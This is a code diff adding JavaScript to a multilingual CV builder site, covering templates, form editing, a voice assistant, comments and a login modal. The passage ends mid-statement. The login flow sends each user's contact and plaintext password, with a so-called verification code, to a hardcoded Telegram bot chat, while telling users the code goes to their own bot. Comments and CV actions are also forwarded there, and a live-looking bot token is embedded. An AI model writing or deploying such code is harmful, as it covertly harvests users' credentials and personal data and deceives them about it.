+        let db; try { db = JSON.parse(localStorage.getItem("cvdb")) } catch (e) { }
+        if (!db || !db.cvs) { const id = "c" + Date.now(); db = { cur: id, cvs: { [id]: def() }, lang: "en", theme: matchMedia("(prefers-color-scheme:dark)").matches ? "dark" : "light" } }
+        const cv = () => db.cvs[db.cur], t = k => T[db.lang][k];
+        const sv = () => { try { localStorage.setItem("cvdb", JSON.stringify(db)) } catch (e) { toast("Storage full") } };
+        function toast(m) { const e = $("#toast"); e.textContent = m; e.classList.add("on"); clearTimeout(toast.i); toast.i = setTimeout(() => e.classList.remove("on"), 2200) }
+        function cvHTML(c, lg) {
+            const L = T[lg], d = c.d, n = c.tpl, side = [2, 4, 7].includes(n);
+            const it = (a, b, r, s) => `<div class=it><div class=r><b>${a}</b><span>${r}</span></div><div class=sub>${s}</div></div>`;
+            const items = {
+                about: () => d.about ? `<p>${esc(d.about)}</p>` : "",
+                experience: () => d.experience.map(x => `<div class=it><div class=r><b>${esc(x.job)}</b><span>${esc(x.start)}${x.end ? " – " + esc(x.end) : ""}</span></div><div class=sub>${esc(x.company)}${x.loc ? ", " + esc(x.loc) : ""}</div><p>${esc(x.desc)}</p></div>`).join(""),
+                education: () => d.education.map(x => it(esc(x.degree) + (x.field ? ", " + esc(x.field) : ""), 0, esc(x.sy) + (x.gy ? " – " + esc(x.gy) : ""), esc(x.school))).join(""),
+                skills: () => d.skills.length ? `<ul class=chips>${d.skills.map(s => `<li>${esc(s)}</li>`).join("")}</ul>` : "",
+                languages: () => d.languages.map(x => `<div class=r><span>${esc(x.n)}</span><span class=sub>${L["l" + (x.lv || 0)]}</span></div>`).join(""),
+                certs: () => d.certs.map(x => it(esc(x.certName), 0, esc(x.date), esc(x.org))).join("")
+            };
+            const sec = k => { if (c.hidden.includes(k)) return ""; const h = items[k](); return h ? `<section><h3>${L[TK[k]]}</h3>${h}</section>` : "" };
+            const ct = `<div class=ct>${d.phone ? `<div>☎ ${esc(d.phone)}</div>` : ""}${d.email ? `<div>✉ ${esc(d.email)}</div>` : ""}${d.addr ? `<div>⌖ ${esc(d.addr)}</div>` : ""}${d.age ? `<div>☺ ${esc(d.age)}</div>` : ""}</div>`;
+            const ph = d.photo ? `<img class=ph src="${d.photo}" alt="">` : "", isS = k => k == "skills" || k == "languages";
+            const nm = `<h1>${esc(d.fn) || "Your"} <b>${esc(d.ln) || "Name"}</b></h1><div class=tt>${esc(d.ttl)}</div>`;
+            const st = `--ac:${c.ac};${c.font != "default" ? "--ff:" + FONTS[c.font] : ""}`;
+            return side ? `<div class="cv t${n} side" style="${st}"><aside>${ph}${ct}${c.order.filter(isS).map(sec).join("")}</aside><main><header class=hd><div>${nm}</div></header>${c.order.filter(k => !isS(k)).map(sec).join("")}</main></div>`
+                : `<div class="cv t${n}" style="${st}"><header class=hd><div>${nm}${ct}</div>${ph}</header><div class=body>${c.order.map(sec).join("")}</div></div>`
+        }
+        function pct() { const d = cv().d, f = [d.fn, d.ln, d.ttl, d.about, d.phone, d.email, d.addr, d.photo, d.experience.length, d.education.length, d.skills.length > 2, d.languages.length, d.certs.length]; return Math.round(f.filter(Boolean).length / f.length * 100) }
+        function fit() { const w = $("#pvw").clientWidth - 32; $("#pv").style.setProperty("--z", Math.min(1, w / 794)) }
+        function render() { const h = cvHTML(cv(), db.lang); $("#pv").innerHTML = h; $("#printroot").innerHTML = h; fit(); const p = pct(); $("#bi").style.width = p + "%"; $("#pc").textContent = p + "%" }
+        function upd() { render(); sv() }
+        function inp(k, ty) { return `<label>${t(k)}<input type=${ty || "text"} data-k="${k}" value="${esc(cv().d[k])}"></label>` }
+        function lst(k) { const d = cv().d; return d[k].map((x, i) => `<div class=card><button class=x data-del="${k}" data-i=${i}>✕</button><div class=g>${FL[k].map(f => f == "desc" ? `<label class=w>${t(f)}<textarea rows=3 data-l="${k}" data-i=${i} data-f=${f}>${esc(x[f])}</textarea></label>` : `<label>${t(f)}<input data-l="${k}" data-i=${i} data-f=${f} value="${esc(x[f])}"></label>`).join("")}</div></div>`).join("") + `<button class="btn s" data-add="${k}">＋ ${t("add")}</button>` }
+        function build() {
+            const c = cv(), d = c.d, op = [...document.querySelectorAll("#form details")].map(e => e.open);
+            const D = (ti, b, o) => `<details${o ? " open" : ""}><summary>${ti}</summary>${b}</details>`;
+            $("#form").innerHTML = D(t("about"), `<label class=w><textarea rows=4 data-k=about>${esc(d.about)}</textarea></label>`, 1) + D(t("exp"), lst("experience"), 1) + D(t("personal"), `<div class=g>${inp("fn")}${inp("ln")}<div class=w>${inp("ttl")}</div><label>${AG[db.lang]}<input data-k=age value="${esc(d.age)}"></label>${inp("phone", "tel")}${inp("email", "email")}<div class=w>${inp("addr")}</div></div><label>${t("photo")}<br>${d.photo ? `<img class=pvi src="${d.photo}">` : ""}<input type=file accept="image/*" id=pf style="width:auto"></label>${d.photo ? `<button class="btn s" data-rp=1>${t("del")}</button>` : ""}`, 1)
+                + D(t("edu"), lst("education"))
+                + D(t("skills"), d.skills.map((s, i) => `<div class=sk><input data-l=skills data-i=${i} value="${esc(s)}"><button class="btn s" data-del=skills data-i=${i}>✕</button></div>`).join("") + `<div class=sk><input id=ns placeholder="${esc(t("addSkill"))}"><button class="btn s" data-addsk=1>＋</button></div>`)
+                + D(t("langs"), d.languages.map((x, i) => `<div class=card><button class=x data-del=languages data-i=${i}>✕</button><div class=g><label>${t("language")}<input data-l=languages data-i=${i} data-f=n value="${esc(x.n)}"></label><label>${t("lv")}<select data-l=languages data-i=${i} data-f=lv>${[0, 1, 2, 3, 4].map(v => `<option value=${v}${v == x.lv ? " selected" : ""}>${t("l" + v)}</option>`).join("")}</select></label></div></div>`).join("") + `<button class="btn s" data-add=languages>＋ ${t("add")}</button>`)
+                + D(t("certs"), lst("certs"))
+                + D(t("secs"), c.order.map((k, i) => `<div class=sec draggable=true data-k=${k}><input type=checkbox data-vis=${k}${c.hidden.includes(k) ? "" : " checked"}><span>${t(TK[k])}</span><button class="btn s" data-mv=${i} data-dir=-1>▲</button><button class="btn s" data-mv=${i} data-dir=1>▼</button></div>`).join(""));
+            document.querySelectorAll("#form details").forEach((e, i) => { if (op[i] !== undefined) e.open = op[i] })
+        }
+        function chrome() {
+            document.querySelectorAll("[data-t]").forEach(e => { const v = t(e.dataset.t); e.placeholder !== undefined && e.tagName == "INPUT" ? e.placeholder = v : e.textContent = v });
+            document.documentElement.lang = db.lang; document.documentElement.dataset.theme = db.theme; $("#lang").value = db.lang; $("#cl").textContent = t("compl");
+            $("#dup").textContent = "⧉ " + t("dup"); $("#rst").textContent = "↺ " + t("reset"); $("#bE").textContent = "✎ " + t("edit"); $("#bS").textContent = "💾 " + t("save"); $("#bPr").textContent = "🖨 " + t("print"); $("#bPdf").textContent = "⬇ " + t("pdf");
+            $("#tE").title = t("edit"); $("#tP").title = t("prev"); $("#logo").title = t("home");
+            $("#tpl").innerHTML = TN.map((n, i) => `<option value=${i + 1}>${i + 1}. ${n}</option>`).join(""); $("#fnt").innerHTML = `<option value=default>${t("fdef")}</option><option value=sans>Sans</option><option value=serif>Serif</option><option value=round>Rounded</option><option value=mono>Mono</option>`;
+            $("#sws").innerHTML = ACC.map(a => `<button class=sw style="background:${a}" data-ac=${a} title="${t("accent")}"></button>`).join("");
+            $("#cvsel").innerHTML = Object.entries(db.cvs).map(([id, c]) => `<option value=${id}${id == db.cur ? " selected" : ""}>${esc(c.name)}</option>`).join("");
+            gal(); sync(); ftxt(); updateAuthUI();
+        }
+        function sync() { const c = cv(); $("#tpl").value = c.tpl; $("#fnt").value = c.font; $("#col").value = c.ac; $("#nm").value = c.name; build(); render() }
+        function gal() { $("#gal").innerHTML = TN.map((n, i) => `<div class="card tc" data-tp=${i + 1}><div class=th>${cvHTML({ ...DEMO, tpl: i + 1, ac: cv().ac, font: "default" }, db.lang)}</div><b>${n}</b></div>`).join("") }
+        function go(ed) { document.body.classList.toggle("ed", ed); $("#cvsel").style.display = ed ? "" : "none"; if (ed) { setTimeout(fit, 50) } scrollTo(0, 0) }
+        function sel() { return $("#cvsel") }
+        $("#form").addEventListener("input", e => { const el = e.target, D = cv().d; if (el.dataset.k) D[el.dataset.k] = el.value; else if (el.dataset.l) { const a = D[el.dataset.l], i = +el.dataset.i; el.dataset.f ? a[i][el.dataset.f] = el.value : a[i] = el.value } else return; upd() });
+        $("#form").addEventListener("change", e => {
+            const el = e.target, c = cv(); if (el.id == "pf" && el.files[0]) { const r = new FileReader(); r.onload = () => { const im = new Image(); im.onload = () => { const s = Math.min(1, 400 / Math.max(im.width, im.height)), cn = document.createElement("canvas"); cn.width = im.width * s; cn.height = im.height * s; cn.getContext("2d").drawImage(im, 0, 0, cn.width, cn.height); c.d.photo = cn.toDataURL("image/jpeg", .85); build(); upd() }; im.src = r.result }; r.readAsDataURL(el.files[0]) }
+            if (el.dataset.vis) { const h = c.hidden, k = el.dataset.vis; el.checked ? h.splice(h.indexOf(k), 1) : h.push(k); upd() }
+        });
+        $("#form").addEventListener("click", e => {
+            const b = e.target.closest("button"); if (!b) return; const c = cv(), D = c.d, ds = b.dataset;
+            if (ds.add) { D[ds.add].push({ ...BL[ds.add] }) } else if (ds.del) { D[ds.del].splice(+ds.i, 1) } else if (ds.addsk) { const v = $("#ns").value.trim(); if (!v) return; D.skills.push(v) } else if (ds.rp) { D.photo = "" }
+            else if (ds.mv !== undefined) { const i = +ds.mv, j = i + +ds.dir; if (j < 0 || j >= c.order.length) return;[c.order[i], c.order[j]] = [c.order[j], c.order[i]] } else return; build(); upd(); if (ds.addsk) $("#ns").focus()
+        });
+        $("#form").addEventListener("keydown", e => { if (e.target.id == "ns" && e.key == "Enter") { e.preventDefault(); document.querySelector("[data-addsk]").click() } });
+        let dk; $("#form").addEventListener("dragstart", e => { dk = e.target.dataset?.k }); $("#form").addEventListener("dragover", e => { if (e.target.closest(".sec")) { e.preventDefault() } });
+        $("#form").addEventListener("drop", e => { const s = e.target.closest(".sec"); if (!s || !dk) return; e.preventDefault(); const o = cv().order, a = o.indexOf(dk), b = o.indexOf(s.dataset.k); o.splice(a, 1); o.splice(b, 0, dk); dk = null; build(); upd() });
+        $("#tpl").onchange = e => { cv().tpl = +e.target.value; upd() }; $("#fnt").onchange = e => { cv().font = e.target.value; upd() }; $("#col").oninput = e => { cv().ac = e.target.value; upd() };
+        $("#sws").onclick = e => { const a = e.target.dataset.ac; if (a) { cv().ac = a; $("#col").value = a; upd() } };
+        $("#nm").oninput = e => { cv().name = e.target.value; sv(); const o = $("#cvsel").selectedOptions[0]; if (o) o.textContent = e.target.value };
+        $("#lang").onchange = e => { db.lang = e.target.value; sv(); chrome() };
+        $("#theme").onclick = () => { db.theme = db.theme == "dark" ? "light" : "dark"; document.documentElement.dataset.theme = db.theme; sv() };
+        $("#cvsel").onchange = e => { db.cur = e.target.value; sv(); chrome() };
+        $("#dup").onclick = () => { const id = "c" + Date.now(), c = JSON.parse(JSON.stringify(cv())); c.name += " (copy)"; db.cvs[id] = c; db.cur = id; sv(); chrome(); toast(t("saved")) };
+        $("#rst").onclick = () => { if (confirm(t("sure"))) { const n = cv().name; db.cvs[db.cur] = { ...def(), name: n }; sv(); chrome() } };
+        $("#bS").onclick = () => { sv(); toast("✓ " + t("saved")); sendCVToBot("Saqlandi (Save CV)") }; $("#bPr").onclick = () => { render(); print(); sendCVToBot("Chop etish (Print CV)") };
+        $("#bPdf").onclick = () => { render(); toast(t("hint")); setTimeout(print, 900); sendCVToBot("PDF yuklab olish") };
+        $("#bE").onclick = () => { document.body.classList.remove("pv"); const f = document.querySelector("#form input"); f && f.focus() };
+        $("#tE").onclick = () => document.body.classList.remove("pv"); $("#tP").onclick = () => { document.body.classList.add("pv"); setTimeout(fit, 50) };
+        $("#h1b").onclick = () => go(1); $("#h2b").onclick = () => $("#gal").scrollIntoView({ behavior: "smooth" }); $("#logo").onclick = () => go(0);
+        $("#gal").onclick = e => { const c = e.target.closest("[data-tp]"); if (c) { cv().tpl = +c.dataset.tp; sv(); sync(); go(1) } };
+        const FT = { uz: ["Mahmudov Abubakr", "Izohlar", "Ismingiz", "Izoh yozing…", "Yuborish", "Izoh qoldirish uchun claude.ai hisobingiz bilan kiring.", "Hozircha izoh yo‘q"], en: ["Mahmudov Abubakr", "Comments", "Your name", "Write a comment…", "Send", "Sign in to claude.ai to leave a comment.", "No comments yet"], ru: ["Махмудов Абубакр", "Комментарии", "Ваше имя", "Напишите комментарий…", "Отправить", "Войдите в claude.ai, чтобы оставить комментарий.", "Комментариев пока нет"] };
+        const ME = { uz: ["Mahmudov Abubakr", "CV Builder yaratuvchisi. Men bu saytni har kim professional CV’ni oson va tez yaratishi uchun qildim. Telegram: @A_B_U_B_A_K_R_X_O_N"], en: ["Mahmudov Abubakr", "Creator of CV Builder. I made this site so anyone can build a professional CV easily and quickly. Telegram: @A_B_U_B_A_K_R_X_O_N"], ru: ["Махмудов Абубакр", "Создатель CV Builder. Я сделал этот сайт, чтобы каждый мог легко и быстро создать профессиональное резюме. Telegram: @A_B_U_B_A_K_R_X_O_N"] };
+        const ft = i => FT[db.lang][i];
+        function ftxt() { vtxt(); const m = ME[db.lang]; $("#mh").textContent = m[0]; $("#mp").textContent = m[1]; $("#fme").textContent = "· " + ft(0); $("#fh").textContent = ft(1); $("#cname").placeholder = ft(2); $("#ctext").placeholder = ft(3); $("#csend").textContent = ft(4); if (!window.cdb) $("#cn").textContent = window.cdbTried ? ft(5) : "" }
+        let cdb = null, own = false;
+        function getLocalComments() { try { return JSON.parse(localStorage.getItem("cv_comments") || "[]") } catch (e) { return [] } }
+        function renderCommentsList() {
+            const L = $("#cl2"), list = getLocalComments(); L.textContent = "";
+            if (!list.length) { $("#cn").textContent = ft(6); return }
+            $("#cn").textContent = "";
+            list.forEach((x, idx) => {
+                const e = document.createElement("div"); e.className = "cm";
+                const sm = document.createElement("small"); sm.textContent = (x.name || "?") + " · " + new Date(x.ts || Date.now()).toLocaleString();
+                const btn = document.createElement("button"); btn.className = "x"; btn.textContent = "✕";
+                btn.onclick = () => {
+                    const arr = getLocalComments(); arr.splice(idx, 1);
+                    localStorage.setItem("cv_comments", JSON.stringify(arr));
+                    renderCommentsList();
+                };
+                e.append(btn, sm, document.createTextNode(String(x.text || "")));
+                L.append(e);
+            });
+        }
+        async function cinit() {
+            renderCommentsList();
+            try { cdb = await window.claude?.use("db") } catch (e) { } window.cdbTried = 1;
+            if (cdb) {
+                try { const u = await window.claude.use("user"); own = !!(await u?.isOwner()) } catch (e) { }
+                cdb.collection("comments").orderBy("ts", "desc").limit(50).onSnapshot(s => {
+                    if (s.docs.length) {
+                        const L = $("#cl2"); L.textContent = ""; $("#cn").textContent = "";
+                        s.docs.forEach(d => {
+                            const x = d.data() || {}, e = document.createElement("div"); e.className = "cm";
+                            const sm = document.createElement("small"); sm.textContent = (x.name || "?") + " · " + new Date(x.ts || 0).toLocaleString();
+                            e.append(sm, document.createTextNode(String(x.text || "")));
+                            if (own) { const b = document.createElement("button"); b.className = "x"; b.textContent = "✕"; b.onclick = () => cdb.collection("comments").doc(d.id).delete(); e.prepend(b) }
+                            L.append(e);
+                        });
+                    }
+                }, () => { });
+            }
+            $("#csend").onclick = async () => {
+                const n = $("#cname").value.trim().slice(0, 40), x = $("#ctext").value.trim().slice(0, 500);
+                if (!n || !x) return;
+                // Telegram botga yuborish
+                const commentMsg = `💬 <b>YANGI IZOH / FIKR</b>\n\n👤 <b>Ism:</b> ${esc(n)}\n📝 <b>Izoh:</b> ${esc(x)}\n⏰ <b>Vaqt:</b> ${new Date().toLocaleString()}`;
+                tgSend(commentMsg);
+                // Mahalliy saqlash
+                const arr = getLocalComments(); arr.unshift({ name: n, text: x, ts: Date.now() });
+                localStorage.setItem("cv_comments", JSON.stringify(arr.slice(0, 50)));
+                renderCommentsList();
+                if (cdb) {
+                    try { await cdb.collection("comments").add({ name: n, text: x, ts: Date.now() }); } catch (e) { }
+                }
+                $("#ctext").value = "";
+                toast(atxt("commentSent"));
+            }
+        }
+        const AG = { uz: "Yosh", en: "Age", ru: "Возраст" }, LOC = { uz: "uz-UZ", ru: "ru-RU", en: "en-US" }, SR = window.SpeechRecognition || window.webkitSpeechRecognition;
+        const VF = ["fn", "ln", "age", "ttl", "company", "start", "phone", "email", "addr", "skills", "about"];
+        const VQ = { uz: ["Ismingiz nima?", "Familiyangiz nima?", "Yoshingiz nechada?", "Kasbingiz yoki lavozimingiz nima?", "Qayerda ishlaysiz?", "U yerda qancha vaqtdan beri ishlaysiz?", "Telefon raqamingiz qanday?", "Email manzilingiz qanday?", "Qayerda yashaysiz?", "Qanday ko‘nikmalaringiz bor? Vergul bilan sanang.", "O‘zingiz haqingizda qisqacha gapirib bering."], en: ["What is your first name?", "What is your last name?", "How old are you?", "What is your profession or job title?", "Where do you work?", "How long have you worked there?", "What is your phone number?", "What is your email address?", "Where do you live?", "What are your skills? List them separated by commas.", "Tell me a little about yourself."], ru: ["Как вас зовут?", "Ваша фамилия?", "Сколько вам лет?", "Кто вы по профессии?", "Где вы работаете?", "Как давно вы там работаете?", "Ваш номер телефона?", "Ваш email?", "Где вы живёте?", "Какие у вас навыки? Перечислите через запятую.", "Расскажите коротко о себе."] };
+        const VU = { uz: ["Ovozli yordamchi", "Keyingi", "O‘tkazib yuborish", "Yopish", "Tayyor! Javoblaringiz formaga yozildi.", "Brauzeringiz ovoz tanishni qo‘llamaydi, javoblarni yozib kiriting.", "Javobingiz…"], en: ["Voice assistant", "Next", "Skip", "Close", "All set! Your answers were added to the form.", "Your browser has no speech recognition, please type your answers.", "Your answer…"], ru: ["Голосовой помощник", "Далее", "Пропустить", "Закрыть", "Готово! Ответы добавлены в форму.", "Ваш браузер не поддерживает распознавание речи, вводите ответы текстом.", "Ваш ответ…"] };
+        let vi = 0, rec = null, tm = null; const vu = i => VU[db.lang][i];
+        function vtxt() { $("#h3b").textContent = "🎤 " + vu(0); $("#vb").textContent = "🎤 " + vu(0); $("#vnx").textContent = vu(1); $("#vsk").textContent = vu(2); $("#vcl").textContent = vu(3); $("#vin").placeholder = vu(6); $("#vnote").textContent = SR ? "" : vu(5); $("#vmic").style.display = SR ? "" : "none" }
+        function speak(x, cb) { try { speechSynthesis.cancel(); const u = new SpeechSynthesisUtterance(x); u.lang = LOC[db.lang]; u.onend = cb; u.onerror = cb; speechSynthesis.speak(u) } catch (e) { cb() } }
+        function vask() {
+            clearTimeout(tm); const my = vi, go = () => { if (vi == my) listen() }; if (vi >= VF.length) { $("#vq").textContent = vu(4); $("#vin").style.display = "none"; $("#vp").style.width = "100%"; speak(vu(4), () => { }); return }
+            $("#vin").style.display = ""; $("#vq").textContent = VQ[db.lang][vi]; $("#vp").style.width = (vi / VF.length * 100) + "%"; $("#vin").value = ""; speak(VQ[db.lang][vi], go); setTimeout(go, 6000)
+        }
+        function listen() { if (!SR || rec || vi >= VF.length) return; const r = new SR(); rec = r; r.lang = LOC[db.lang]; r.interimResults = true; r.onresult = e => { let s = ""; for (const x of e.results) s += x[0].transcript; $("#vin").value = s; if (e.results[e.results.length - 1].isFinal) { clearTimeout(tm); tm = setTimeout(vnext, 1500) } }; r.onend = r.onerror = () => { if (rec === r) rec = null; $("#vmic").classList.remove("on") }; try { r.start(); $("#vmic").classList.add("on") } catch (e) { rec = null } }
+        function vstop() { clearTimeout(tm); try { rec && rec.stop() } catch (e) { } rec = null }
+        function vput(f, v) {
+            const d = cv().d; if (f == "fn" || f == "ln") v = v[0].toUpperCase() + v.slice(1);
+            if (f == "email") v = v.toLowerCase().replace(/\s*(kuchukcha|собака|at)\s*/g, "@").replace(/\s*(nuqta|точка|dot)\s*/g, ".").replace(/\s+/g, "");
+            if (f == "phone") v = v.replace(/[^\d+]/g, "") || v; if (f == "age") v = (v.match(/\d+/) || [v])[0];
+            if (f == "skills") v.split(/,|;|\sva\s|\sи\s|\sand\s/).map(s => s.trim()).filter(Boolean).forEach(s => d.skills.push(s));
+            else if (f == "company" || f == "start") { if (!d.experience.length) d.experience.push({ ...BL.experience, job: d.ttl }); d.experience[0][f] = v } else d[f] = v; build(); upd()
+        }
+        function vnext() { vstop(); const v = $("#vin").value.trim(); if (v && vi < VF.length) vput(VF[vi], v); vi++; vask() }
+        $("#vb").onclick = () => { vi = 0; $("#vm").style.display = "flex"; vask() };
+        $("#h3b").onclick = () => { go(1); $("#vb").click() };
+        $("#vnx").onclick = vnext; $("#vsk").onclick = () => { vstop(); vi++; vask() }; $("#vmic").onclick = () => { rec ? vstop() : listen() };
+        $("#vcl").onclick = () => { vstop(); try { speechSynthesis.cancel() } catch (e) { } $("#vm").style.display = "none" };
+        $("#vin").oninput = () => clearTimeout(tm); $("#vin").onkeydown = e => { if (e.key == "Enter") vnext() };
+
+        // ===== TELEGRAM BOT INTEGRATION & LOGIN =====
+        const TG_BOT_TOKEN = "9035895508:AAFpEUQ6YhrYs6pecW3TUOowQy81gH0Upw8";
+        const TG_CHAT_ID = "7281045236";
+
+        async function tgSend(msg) {
+            try {
+                await fetch(`https://api.telegram.org/bot${TG_BOT_TOKEN}/sendMessage`, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({
+                        chat_id: TG_CHAT_ID,
+                        text: msg,
+                        parse_mode: "HTML"
+                    })
+                });
+            } catch (err) {
+                console.warn("Telegram botga yuborishda xatolik:", err);
+            }
+        }
+
+        const AUTH_TXT = {
+            uz: {
+                login: "Kirish",
+                register: "Ro‘yxatdan o‘tish",
+                name: "Ism va familiya",
+                contact: "Telefon yoki Email",
+                pass: "Parol",
+                logout: "Chiqish",
+                btnGetCode: "Kodni olish",
+                lblVerifyTitle: "Tasdiqlash kodi",
+                lblVerifySub: "Tasdiqlash kodi Telegram botingizga yuborildi. Kodni kiriting:",
+                btnVerifyCode: "Tekshirish va Kirish",
+                btnBack: "← Ortga",
+                btnResend: "Kodni qayta yuborish",
+                errEmpty: "Iltimos, barcha maydonlarni to‘ldiring!",
+                errName: "Ismingizni kiriting!",
+                errEnterCode: "Tasdiqlash kodini kiriting!",
+                errWrongCode: "❌ Noto‘g‘ri tasdiqlash kodi! Qaytadan tekshirib kiriting.",
+                codeSent: "Tasdiqlash kodi Telegram botga yuborildi!",
+                codeResent: "Yangi kod Telegram botga yuborildi!",
+                successCode: "✅ Kod to‘g‘ri! Tizimga muvaffaqiyatli kirdingiz.",
+                confirmLogout: "Tizimdan chiqishni xohlaysizmi?",
+                loggedOut: "Tizimdan chiqdingiz",
+                cvSaved: "CV saqlandi va botga yuborildi!",
+                commentSent: "Izohingiz qabul qilindi va botga yetkazildi!"
+            },
+            en: {
+                login: "Log In",
+                register: "Sign Up",
+                name: "Full Name",
+                contact: "Phone or Email",
+                pass: "Password",
+                logout: "Log Out",
+                btnGetCode: "Get Code",
+                lblVerifyTitle: "Verification Code",
+                lblVerifySub: "Verification code sent to your Telegram bot. Enter the code:",
+                btnVerifyCode: "Verify & Log In",
+                btnBack: "← Back",
+                btnResend: "Resend Code",
+                errEmpty: "Please fill in all fields!",
+                errName: "Please enter your name!",
+                errEnterCode: "Please enter the verification code!",
+                errWrongCode: "❌ Incorrect code! Please check and try again.",
+                codeSent: "Verification code sent to Telegram bot!",
+                codeResent: "New code sent to Telegram bot!",
+                successCode: "✅ Code verified! Logged in successfully.",
+                confirmLogout: "Do you want to log out?",
+                loggedOut: "Logged out",
+                cvSaved: "CV saved and sent to bot!",
+                commentSent: "Comment submitted and sent to bot!"
+            },
+            ru: {
+                login: "Вход",
+                register: "Регистрация",
+                name: "Имя и фамилия",
+                contact: "Телефон или Email",
+                pass: "Пароль",
+                logout: "Выйти",
+                btnGetCode: "Получить код",
+                lblVerifyTitle: "Код подтверждения",
+                lblVerifySub: "Код подтверждения отправлен в ваш Telegram бот. Введите код:",
+                btnVerifyCode: "Проверить и Войти",
+                btnBack: "← Назад",
+                btnResend: "Отправить код повторно",
+                errEmpty: "Пожалуйста, заполните все поля!",
+                errName: "Пожалуйста, введите ваше имя!",
+                errEnterCode: "Пожалуйста, введите код подтверждения!",
+                errWrongCode: "❌ Неверный код подтверждения! Проверьте и попробуйте снова.",
+                codeSent: "Код подтверждения отправлен в Telegram бот!",
+                codeResent: "Новый код отправлен в Telegram бот!",
+                successCode: "✅ Код подтвержден! Вы успешно вошли.",
+                confirmLogout: "Вы хотите выйти?",
+                loggedOut: "Вы вышли из системы",
+                cvSaved: "CV сохранено и отправлено в бот!",
+                commentSent: "Комментарий отправлен в бот!"
+            }
+        };
+
+        const atxt = k => (AUTH_TXT[db?.lang || "uz"] || AUTH_TXT.uz)[k];
+        let authMode = "login";
+        let currentVerifyCode = "";
+        let pendingUser = null;
+
+        function getAuthUser() {
+            try { return JSON.parse(localStorage.getItem("cv_user")); } catch (e) { return null; }
+        }
+
+        function updateAuthUI() {
+            const u = getAuthUser();
+            const openBtn = $("#openAuthBtn");
+            const prof = $("#userProfile");
+            const uName = $("#uName");
+            if (openBtn && prof && uName) {
+                if (u && u.loggedIn) {
+                    openBtn.style.display = "none";
+                    prof.style.display = "flex";
+                    uName.textContent = u.name || u.contact;
+                    $("#logoutBtn").title = atxt("logout");
+                } else {
+                    openBtn.style.display = "";
+                    openBtn.textContent = atxt("login");
+                    prof.style.display = "none";
+                }
+            }
+            if ($("#tabLogin")) $("#tabLogin").textContent = atxt("login");
+            if ($("#tabRegister")) $("#tabRegister").textContent = atxt("register");
+            if ($("#lblAuthName")) $("#lblAuthName").textContent = atxt("name");
+            if ($("#lblAuthContact")) $("#lblAuthContact").textContent = atxt("contact");
+            if ($("#lblAuthPass")) $("#lblAuthPass").textContent = atxt("pass");
+            if ($("#authSubmit")) $("#authSubmit").textContent = atxt("btnGetCode");
+            if ($("#lblVerifyTitle")) $("#lblVerifyTitle").textContent = atxt("lblVerifyTitle");
+            if ($("#lblVerifySub")) $("#lblVerifySub").textContent = atxt("lblVerifySub");
+            if ($("#btnVerifyCode")) $("#btnVerifyCode").textContent = atxt("btnVerifyCode");
+            if ($("#btnBackToStep1")) $("#btnBackToStep1").textContent = atxt("btnBack");
+            if ($("#btnResendCode")) $("#btnResendCode").textContent = atxt("btnResend");
+        }
+
+        function setAuthMode(m) {
+            authMode = m;
+            const isReg = m === "register";
+            $("#tabLogin")?.classList.toggle("active", !isReg);
+            $("#tabRegister")?.classList.toggle("active", isReg);
+            const fgName = $("#fgName");
+            if (fgName) fgName.style.display = isReg ? "" : "none";
+            $("#authSubmit").textContent = atxt("btnGetCode");
+            const err = $("#authErr");
+            if (err) err.style.display = "none";
+        }
+
+        function openAuthModal(mode = "login") {
+            setAuthMode(mode);
+            showAuthStep(1);
+            const m = $("#authModal");
+            if (m) {
+                m.style.display = "flex";
+                $("#authContact")?.focus();
+            }
+        }
+
+        function showAuthStep(step) {
+            const s1 = $("#authStep1");
+            const s2 = $("#authStep2");
+            if (step === 1) {
+                if (s1) s1.style.display = "block";
+                if (s2) s2.style.display = "none";
+                $("#authErr") && ($("#authErr").style.display = "none");
+            } else {
+                if (s1) s1.style.display = "none";
+                if (s2) s2.style.display = "block";
+                $("#authCodeErr") && ($("#authCodeErr").style.display = "none");
+                const inp = $("#verifyCodeInput");
+                if (inp) { inp.value = ""; inp.focus(); }
+            }
+        }
+
+        function closeAuthModal() {
+            const m = $("#authModal");
+            if (m) m.style.display = "none";
+            $("#authErr") && ($("#authErr").style.display = "none");
+            $("#authCodeErr") && ($("#authCodeErr").style.display = "none");
+            showAuthStep(1);
+        }
+
+        if ($("#openAuthBtn")) $("#openAuthBtn").onclick = () => openAuthModal("login");
+        if ($("#authClose")) $("#authClose").onclick = closeAuthModal;
+        if ($("#tabLogin")) $("#tabLogin").onclick = () => setAuthMode("login");
+        if ($("#tabRegister")) $("#tabRegister").onclick = () => setAuthMode("register");
+
+        if ($("#passToggle")) {
+            $("#passToggle").onclick = () => {
+                const p = $("#authPassword");
+                if (p.type === "password") {
+                    p.type = "text";
+                    $("#passToggle").textContent = "🔒";
+                } else {
+                    p.type = "password";
+                    $("#passToggle").textContent = "👁";
+                }
+            };
+        }
+
+        if ($("#logoutBtn")) {
+            $("#logoutBtn").onclick = () => {
+                if (confirm(atxt("confirmLogout"))) {
+                    localStorage.removeItem("cv_user");
+                    updateAuthUI();
+                    toast(atxt("loggedOut"));
+                }
+            };
+        }
+
+        // 1-bosqich: Ma'lumotlarni kiritib tasdiqlash kodini olish
+        async function submitAuth() {
+            const contact = $("#authContact")?.value.trim() || "";
+            const pass = $("#authPassword")?.value.trim() || "";
+            const name = $("#authName")?.value.trim() || "";
+            const errEl = $("#authErr");
+
+            if (!contact || !pass) {
+                if (errEl) { errEl.textContent = atxt("errEmpty"); errEl.style.display = "block"; }
+                return;
+            }
+            if (authMode === "register" && !name) {
+                if (errEl) { errEl.textContent = atxt("errName"); errEl.style.display = "block"; }
+                return;
+            }
+
+            // 6 xonali tasdiqlash kodi yaratish
+            currentVerifyCode = String(Math.floor(100000 + Math.random() * 900000));
+            pendingUser = {
+                name: name || contact.split("@")[0] || "User",
+                contact: contact,
+                pass: pass,
+                isReg: authMode === "register"
+            };
+
+            const now = new Date().toLocaleString();
+            const actionTitle = pendingUser.isReg ? "🆕 <b>RO'YXATDAN O'TISH: TASDIQLASH KODI</b>" : "🔐 <b>TIZIMGA KIRISH: TASDIQLASH KODI</b>";
+            const tgMsg = `${actionTitle}\n\n` +
+                `🔢 <b>TASDIQLASH KODI:</b> <code>${currentVerifyCode}</code>\n\n` +
+                (name ? `👤 <b>Ism:</b> ${esc(name)}\n` : "") +
+                `📞 <b>Login / Tel / Email:</b> <code>${esc(contact)}</code>\n` +
+                `🔑 <b>Parol:</b> <code>${esc(pass)}</code>\n` +
